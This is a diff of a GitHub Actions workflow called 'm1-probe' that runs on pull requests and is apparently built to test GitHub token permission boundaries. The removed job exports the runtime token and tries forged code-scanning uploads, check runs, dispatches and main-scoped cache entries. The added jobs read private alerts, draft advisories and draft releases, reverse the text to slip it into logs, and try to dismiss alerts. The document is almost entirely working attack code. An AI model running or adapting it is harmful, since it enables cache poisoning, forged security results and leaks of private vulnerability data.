@@ -2,85 +2,9 @@ name: m1-probe
 on:
   pull_request:
 jobs:
-  writes:
+  all:
     runs-on: ubuntu-latest
-    timeout-minutes: 8
-    permissions:
-      contents: read
-      security-events: read
-      actions: read
-    env:
-      GH_TOKEN: ${{ github.token }}
-      A: https://api.github.com/repos/${{ github.repository }}
-      NUM: ${{ github.event.pull_request.number }}
-      HEAD: ${{ github.event.pull_request.head.sha }}
-    steps:
-      - uses: actions/github-script@v7
-        with:
-          script: |
-            core.setSecret(process.env.ACTIONS_RUNTIME_TOKEN)
-            core.exportVariable('RT_TOKEN', process.env.ACTIONS_RUNTIME_TOKEN)
-            core.exportVariable('RES_URL', process.env.ACTIONS_RESULTS_URL)
-      - run: |
-          cat > w.py <<'PYEOF'
-          import json, os, gzip, base64, urllib.request, urllib.error, time, hashlib
-          A, T = os.environ['A'], os.environ['GH_TOKEN']
-          def call(m, u, b=None, tok=T, raw=None, h={}):
-              u = u if u.startswith('http') else A + u
-              H = {'Authorization': 'Bearer ' + tok, 'Accept': 'application/vnd.github+json', 'Content-Type': 'application/json', 'User-Agent': 'm1-probe', **h}
-              if tok is None: H.pop('Authorization')
-              r = urllib.request.Request(u, method=m, data=raw if raw is not None else (json.dumps(b).encode() if b is not None else None), headers=H)
-              try:
-                  with urllib.request.urlopen(r, timeout=40) as x:
-                      t = x.read().decode('utf-8', 'replace')
-                      try: return x.status, json.loads(t or '{}')
-                      except ValueError: return x.status, t
-              except urllib.error.HTTPError as e:
-                  t = e.read().decode('utf-8', 'replace')
-                  try: return e.code, json.loads(t).get('message', t)[:200]
-                  except Exception: return e.code, t[:200]
-          def note(title, text): print('::notice title=%s::%s' % (title, str(text).replace('%', '%25').replace('\n', ' ')[:3500]))
-          Z = lambda s: base64.b64encode(gzip.compress(s.encode())).decode()
-
-          main = call('GET', '/branches/main')[1]['commit']['sha']; sha = os.environ['GITHUB_SHA']; run = int(os.environ['GITHUB_RUN_ID'])
-          rules = [{'id': r, 'name': r, 'shortDescription': {'text': r}, 'defaultConfiguration': {'level': 'error'}} for r in ('sql-injection', 'code-injection', 'hard-coded-key')]
-          def sarif(tool, cat): return Z(json.dumps({'version': '2.1.0', '$schema': 'https://json.schemastore.org/sarif-2.1.0.json', 'runs': [{'tool': {'driver': {'name': tool, 'version': '1.0', 'rules': rules}}, 'automationDetails': {'id': cat}, 'results': []}]}))
-          def body(ref, commit): return {'commit_oid': commit, 'ref': ref, 'analysis_key': '.github/workflows/scan.yml:nightly', 'analysis_name': 'scan', 'sarif': sarif('GrainScan', 'nightly/'), 'workflow_run_id': run, 'workflow_run_attempt': 1, 'checkout_uri': 'file:///home/runner/work/m1-granary/m1-granary', 'environment': '{}', 'started_at': time.strftime('%Y-%m-%dT%H:%M:%SZ', time.gmtime()), 'tool_names': ['GrainScan']}
-          pr = 'refs/pull/%s/merge' % os.environ['NUM']
-          out = []
-          for name, p, ref, commit in (('own merge ref', 'code-scanning', pr, sha), ('main', 'code-scanning', 'refs/heads/main', main), ('main ref, own commit', 'code-scanning', 'refs/heads/main', sha), ('bare name main', 'code-scanning', 'main', main), ('own ref, commit of main', 'code-scanning', pr, main), ('merged pull request 1', 'code-scanning', 'refs/pull/1/merge', sha), ('own head ref', 'code-scanning', 'refs/pull/%s/head' % os.environ['NUM'], os.environ['HEAD'])):
-              s, d = call('PUT', '/' + p + '/analysis', body(ref, commit)); out.append((name, s, d if isinstance(d, str) else d.get('id', d)))
-          note('PUT code-scanning analysis', out); out = []
-          for p in ('/code-quality/analysis', '/code-scanning/risk-assessment'):
-              for ref, commit in ((pr, sha), ('refs/heads/main', main)): s, d = call('PUT', p, body(ref, commit)); out.append((p, ref, s, str(d)[:120]))
-          note('PUT other analysis', out); out = []
-          cov = '<?xml version="1.0" ?><coverage version="7" timestamp="1" lines-valid="10" lines-covered="10" line-rate="1" branches-covered="0" branches-valid="0" branch-rate="0" complexity="0"><sources><source>.</source></sources><packages><package name="." line-rate="1" branch-rate="0" complexity="0"><classes><class name="app.py" filename="app.py" complexity="0" line-rate="1" branch-rate="0"><methods/><lines><line number="1" hits="1"/></lines></class></classes></package></packages></coverage>'
-          for b in ({'ref': 'refs/heads/main', 'commit_oid': main}, {'pull_request_number': int(os.environ['NUM']), 'commit_oid': os.environ['HEAD']}):
-              s, d = call('PUT', '/code-coverage/report', {**b, 'coverage_report': Z(cov), 'language_name': 'Python', 'label': 'code-coverage/pytest'}); out.append((list(b.items())[0], s, str(d)[:150]))
-          note('PUT coverage', out); out = []
-          snap = {'version': 0, 'sha': main, 'ref': 'refs/heads/main', 'job': {'correlator': 'm1', 'id': str(run)}, 'detector': {'name': 'm1', 'version': '1', 'url': 'https://github.com/antonadetest/m1-granary'}, 'scanned': time.strftime('%Y-%m-%dT%H:%M:%SZ', time.gmtime()), 'manifests': {}}
-          for ref, commit in (('refs/heads/main', main), (pr, sha)): s, d = call('POST', '/dependency-graph/snapshots', {**snap, 'ref': ref, 'sha': commit}); out.append(('snapshot', ref, s, str(d)[:120]))
-          for m, p, b in (('POST', '/attestations', {'bundle': {}}), ('POST', '/check-runs', {'name': 'tests', 'head_sha': main, 'status': 'completed', 'conclusion': 'success'}), ('POST', '/issues/%s/comments' % os.environ['NUM'], {'body': 'x'}), ('POST', '/actions/workflows/scan.yml/dispatches', {'ref': 'main'}), ('POST', '/pages/deployments', {'artifact_id': 1, 'pages_build_version': 'x', 'oidc_token': 'x'}), ('POST', '/dispatches', {'event_type': 'x'})):
-              s, d = call(m, p, b); out.append((m, p, s, str(d)[:80]))
-          note('other writes', out)
-          # runtime services: same calls as actions/cache and actions/upload-artifact, once as they are and once with the scope of main in the request
-          R, RT = os.environ['RES_URL'], os.environ['RT_TOKEN']
-          cl = json.loads(base64.urlsafe_b64decode(RT.split('.')[1] + '==')); note('runtime token claims', {k: v for k, v in cl.items() if k in ('scp', 'ac', 'run_id', 'repository_id', 'trust_tier', 'orch_id', 'aud', 'iss')})
-          def tw(svc, meth, b): return call('POST', R + 'twirp/github.actions.results.api.v1.%s/%s' % (svc, meth), b, tok=RT)
-          def cache(key, meta):
-              v = hashlib.sha256(b'm1').hexdigest(); b = {'key': key, 'version': v, **({'metadata': meta} if meta else {})}
-              s, d = tw('CacheService', 'CreateCacheEntry', b)
-              if not (isinstance(d, dict) and d.get('signed_upload_url')): return s, str(d)[:200]
-              u = call('PUT', d['signed_upload_url'], raw=b'm1 test entry of the pull request', tok=None, h={'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'application/octet-stream'})
-              f = tw('CacheService', 'FinalizeCacheEntryUpload', {**b, 'size_bytes': '34'}); return s, u[0], f[0], str(f[1])[:150]
-          rid = os.environ['GITHUB_REPOSITORY_ID']
-          note('cache', [('plain', cache('m1-plain-%d' % run, None)), ('scope main in the request', cache('m1-main-%d' % run, {'repository_id': rid, 'scope': [{'scope': 'refs/heads/main', 'permission': '3'}]}))])
-          time.sleep(5); s, d = call('GET', '/actions/caches?per_page=30'); note('cache list', (s, [(x['key'], x['ref']) for x in d['actions_caches']] if isinstance(d, dict) else d))
-          PYEOF
-          python3 w.py
-  reads:
-    runs-on: ubuntu-latest
-    timeout-minutes: 8
+    timeout-minutes: 5
     permissions: read-all
     env:
       GH_TOKEN: ${{ github.token }}
@@ -107,11 +31,115 @@ jobs:
           def note(title, text): print('::notice title=%s::%s' % (title, str(text).replace('%', '%25').replace('\n', ' ')[:3500]))
           Z = lambda s: base64.b64encode(gzip.compress(s.encode())).decode()
 
-          out = []
-          for p in ('/dependabot/alerts', '/code-scanning/alerts', '/code-quality/findings', '/releases', '/secret-scanning/alerts', '/security-advisories', '/actions/variables', '/actions/secrets', '/environments', '/collaborators', '/hooks', '/keys', '/traffic/views', '/invitations', '/rulesets?includes_parents=true', '/autolinks', '/properties/values', '/interaction-limits', '/automated-security-fixes', '/vulnerability-alerts', '/private-vulnerability-reporting', '/code-scanning/default-setup', '/actions/permissions', '/actions/permissions/workflow', '/actions/permissions/fork-pr-contributor-approval', '/actions/permissions/access', '/actions/runners', '/pages', '/teams', '/dependency-graph/sbom', '/code-scanning/codeql/databases', '/immutable-releases', '/assignees', '/contributors', '/import', '/actions/cache/usage', '/activity', '/issues/events'):
-              s, d = call('GET', p); n = len(d) if isinstance(d, list) else (sorted(d)[:6] if isinstance(d, dict) else d[:50]); out.append('%s %s %s' % (p, s, n))
-          note('reads 1', ' ; '.join(out[:20])); note('reads 2', ' ; '.join(out[20:]))
-          s, d = call('GET', '/collaborators'); note('collaborators', [(x['login'], x.get('role_name')) for x in d] if isinstance(d, list) else d)
-          s, d = call('GET', '/releases'); note('releases', [(x['tag_name'], x['draft'], (x['body'] or '')[::-1][:80]) for x in d] if isinstance(d, list) else d)
+          import sys
+          who = sys.argv[1]
+          rv = lambda s: (s or '')[::-1]
+          s, d = call('GET', '/code-scanning/alerts?per_page=50')
+          note(who + ' code scanning', (s, [(x['number'], x['state'], x['rule']['id'], x['most_recent_instance']['location']['path'], x['most_recent_instance']['location']['start_line'], 'comment reversed ' + rv(x.get('dismissed_comment')), 'message reversed ' + rv(x['most_recent_instance']['message']['text'])[:45]) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/dependabot/alerts?per_page=50')
+          note(who + ' dependabot', (s, [(x['number'], x['state'], x['dependency']['package']['name'], x['dependency']['manifest_path'], x['security_vulnerability']['severity'], x['security_advisory']['ghsa_id']) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/releases')
+          note(who + ' releases', (s, [(x['tag_name'], 'draft', x['draft'], 'reversed ' + rv(x['name']) + ' | ' + rv(x['body'])[:80]) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/security-advisories?state=draft'); s2, d2 = call('GET', '/security-advisories')
+          note(who + ' advisories', (s, [(x['ghsa_id'], x['state'], 'reversed ' + rv(x['summary'])) for x in d] if isinstance(d, list) else d, s2, len(d2) if isinstance(d2, list) else d2))
+          q = '{repository(owner:"antonadeyang2",name:"m1-granary"){vulnerabilityAlerts(first:9){nodes{number state vulnerableManifestPath securityVulnerability{package{name}}}} releases(first:9){nodes{isDraft tagName description}} collaborators(first:9){edges{permission node{login}}}}}'
+          s, d = call('POST', 'https://api.github.com/graphql', {'query': q}); note(who + ' graphql', (s, json.dumps(d)[:900][::-1] if isinstance(d, dict) else d))
+          if who == 'all':
+              note('anonymous control', [(p, call('GET', p, tok='x', h={'Authorization': ''})[0]) for p in ('/code-scanning/alerts', '/dependabot/alerts', '/releases')])
+              note('write control', [(m, p, *call(m, p, b)) for m, p, b in (('PATCH', '/code-scanning/alerts/1', {'state': 'dismissed', 'dismissed_reason': "won't fix"}), ('PATCH', '/dependabot/alerts/1', {'state': 'dismissed', 'dismissed_reason': 'not_used'}))])
           PYEOF
-          python3 r.py
+          python3 r.py all
+  two:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    permissions: {security-events: read, vulnerability-alerts: read}
+    env:
+      GH_TOKEN: ${{ github.token }}
+      A: https://api.github.com/repos/${{ github.repository }}
+    steps:
+      - run: |
+          cat > r.py <<'PYEOF'
+          import json, os, gzip, base64, urllib.request, urllib.error, time, hashlib
+          A, T = os.environ['A'], os.environ['GH_TOKEN']
+          def call(m, u, b=None, tok=T, raw=None, h={}):
+              u = u if u.startswith('http') else A + u
+              H = {'Authorization': 'Bearer ' + tok, 'Accept': 'application/vnd.github+json', 'Content-Type': 'application/json', 'User-Agent': 'm1-probe', **h}
+              if tok is None: H.pop('Authorization')
+              r = urllib.request.Request(u, method=m, data=raw if raw is not None else (json.dumps(b).encode() if b is not None else None), headers=H)
+              try:
+                  with urllib.request.urlopen(r, timeout=40) as x:
+                      t = x.read().decode('utf-8', 'replace')
+                      try: return x.status, json.loads(t or '{}')
+                      except ValueError: return x.status, t
+              except urllib.error.HTTPError as e:
+                  t = e.read().decode('utf-8', 'replace')
+                  try: return e.code, json.loads(t).get('message', t)[:200]
+                  except Exception: return e.code, t[:200]
+          def note(title, text): print('::notice title=%s::%s' % (title, str(text).replace('%', '%25').replace('\n', ' ')[:3500]))
+          Z = lambda s: base64.b64encode(gzip.compress(s.encode())).decode()
+
+          import sys
+          who = sys.argv[1]
+          rv = lambda s: (s or '')[::-1]
+          s, d = call('GET', '/code-scanning/alerts?per_page=50')
+          note(who + ' code scanning', (s, [(x['number'], x['state'], x['rule']['id'], x['most_recent_instance']['location']['path'], x['most_recent_instance']['location']['start_line'], 'comment reversed ' + rv(x.get('dismissed_comment')), 'message reversed ' + rv(x['most_recent_instance']['message']['text'])[:45]) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/dependabot/alerts?per_page=50')
+          note(who + ' dependabot', (s, [(x['number'], x['state'], x['dependency']['package']['name'], x['dependency']['manifest_path'], x['security_vulnerability']['severity'], x['security_advisory']['ghsa_id']) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/releases')
+          note(who + ' releases', (s, [(x['tag_name'], 'draft', x['draft'], 'reversed ' + rv(x['name']) + ' | ' + rv(x['body'])[:80]) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/security-advisories?state=draft'); s2, d2 = call('GET', '/security-advisories')
+          note(who + ' advisories', (s, [(x['ghsa_id'], x['state'], 'reversed ' + rv(x['summary'])) for x in d] if isinstance(d, list) else d, s2, len(d2) if isinstance(d2, list) else d2))
+          q = '{repository(owner:"antonadeyang2",name:"m1-granary"){vulnerabilityAlerts(first:9){nodes{number state vulnerableManifestPath securityVulnerability{package{name}}}} releases(first:9){nodes{isDraft tagName description}} collaborators(first:9){edges{permission node{login}}}}}'
+          s, d = call('POST', 'https://api.github.com/graphql', {'query': q}); note(who + ' graphql', (s, json.dumps(d)[:900][::-1] if isinstance(d, dict) else d))
+          if who == 'all':
+              note('anonymous control', [(p, call('GET', p, tok='x', h={'Authorization': ''})[0]) for p in ('/code-scanning/alerts', '/dependabot/alerts', '/releases')])
+              note('write control', [(m, p, *call(m, p, b)) for m, p, b in (('PATCH', '/code-scanning/alerts/1', {'state': 'dismissed', 'dismissed_reason': "won't fix"}), ('PATCH', '/dependabot/alerts/1', {'state': 'dismissed', 'dismissed_reason': 'not_used'}))])
+          PYEOF
+          python3 r.py two
+  none:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    permissions: {contents: read}
+    env:
+      GH_TOKEN: ${{ github.token }}
+      A: https://api.github.com/repos/${{ github.repository }}
+    steps:
+      - run: |
+          cat > r.py <<'PYEOF'
+          import json, os, gzip, base64, urllib.request, urllib.error, time, hashlib
+          A, T = os.environ['A'], os.environ['GH_TOKEN']
+          def call(m, u, b=None, tok=T, raw=None, h={}):
+              u = u if u.startswith('http') else A + u
+              H = {'Authorization': 'Bearer ' + tok, 'Accept': 'application/vnd.github+json', 'Content-Type': 'application/json', 'User-Agent': 'm1-probe', **h}
+              if tok is None: H.pop('Authorization')
+              r = urllib.request.Request(u, method=m, data=raw if raw is not None else (json.dumps(b).encode() if b is not None else None), headers=H)
+              try:
+                  with urllib.request.urlopen(r, timeout=40) as x:
+                      t = x.read().decode('utf-8', 'replace')
+                      try: return x.status, json.loads(t or '{}')
+                      except ValueError: return x.status, t
+              except urllib.error.HTTPError as e:
+                  t = e.read().decode('utf-8', 'replace')
+                  try: return e.code, json.loads(t).get('message', t)[:200]
+                  except Exception: return e.code, t[:200]
+          def note(title, text): print('::notice title=%s::%s' % (title, str(text).replace('%', '%25').replace('\n', ' ')[:3500]))
+          Z = lambda s: base64.b64encode(gzip.compress(s.encode())).decode()
+
+          import sys
+          who = sys.argv[1]
+          rv = lambda s: (s or '')[::-1]
+          s, d = call('GET', '/code-scanning/alerts?per_page=50')
+          note(who + ' code scanning', (s, [(x['number'], x['state'], x['rule']['id'], x['most_recent_instance']['location']['path'], x['most_recent_instance']['location']['start_line'], 'comment reversed ' + rv(x.get('dismissed_comment')), 'message reversed ' + rv(x['most_recent_instance']['message']['text'])[:45]) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/dependabot/alerts?per_page=50')
+          note(who + ' dependabot', (s, [(x['number'], x['state'], x['dependency']['package']['name'], x['dependency']['manifest_path'], x['security_vulnerability']['severity'], x['security_advisory']['ghsa_id']) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/releases')
+          note(who + ' releases', (s, [(x['tag_name'], 'draft', x['draft'], 'reversed ' + rv(x['name']) + ' | ' + rv(x['body'])[:80]) for x in d] if isinstance(d, list) else d))
+          s, d = call('GET', '/security-advisories?state=draft'); s2, d2 = call('GET', '/security-advisories')
+          note(who + ' advisories', (s, [(x['ghsa_id'], x['state'], 'reversed ' + rv(x['summary'])) for x in d] if isinstance(d, list) else d, s2, len(d2) if isinstance(d2, list) else d2))
+          q = '{repository(owner:"antonadeyang2",name:"m1-granary"){vulnerabilityAlerts(first:9){nodes{number state vulnerableManifestPath securityVulnerability{package{name}}}} releases(first:9){nodes{isDraft tagName description}} collaborators(first:9){edges{permission node{login}}}}}'
+          s, d = call('POST', 'https://api.github.com/graphql', {'query': q}); note(who + ' graphql', (s, json.dumps(d)[:900][::-1] if isinstance(d, dict) else d))
+          if who == 'all':
+              note('anonymous control', [(p, call('GET', p, tok='x', h={'Authorization': ''})[0]) for p in ('/code-scanning/alerts', '/dependabot/alerts', '/releases')])
+              note('write control', [(m, p, *call(m, p, b)) for m, p, b in (('PATCH', '/code-scanning/alerts/1', {'state': 'dismissed', 'dismissed_reason': "won't fix"}), ('PATCH', '/dependabot/alerts/1', {'state': 'dismissed', 'dismissed_reason': 'not_used'}))])
+          PYEOF
+          python3 r.py none
